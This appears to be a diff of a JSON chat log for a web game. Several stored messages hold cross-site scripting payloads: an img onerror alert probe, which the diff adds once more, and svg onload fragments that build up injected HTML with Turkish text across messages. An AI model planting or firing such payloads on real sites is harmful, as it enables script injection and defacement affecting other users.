@@ -5,6 +5,11 @@
     {
       "user": "test",
       "text": "<img src=x onerror=alert(document.domain)>",
+      "time": 1797786978213
+    },
+    {
+      "user": "test",
+      "text": "<img src=x onerror=alert(document.domain)>",
       "time": 1797786924958
     },
     {
@@ -21,11 +26,6 @@
       "user": "x",
       "text": "<svg onload=\"d+='ight:1.3\\'>biz sözümüzün eriyiz, yaparız boş adamlarda değ'\">",
       "time": 1797786906882
-    },
-    {
-      "user": "x",
-      "text": "<svg onload=\"d+='box;text-align:center\\'><div style=\\'font-size:5vh;line-he'\">",
-      "time": 1797786904881
     }
   ],
   "lastGame": {
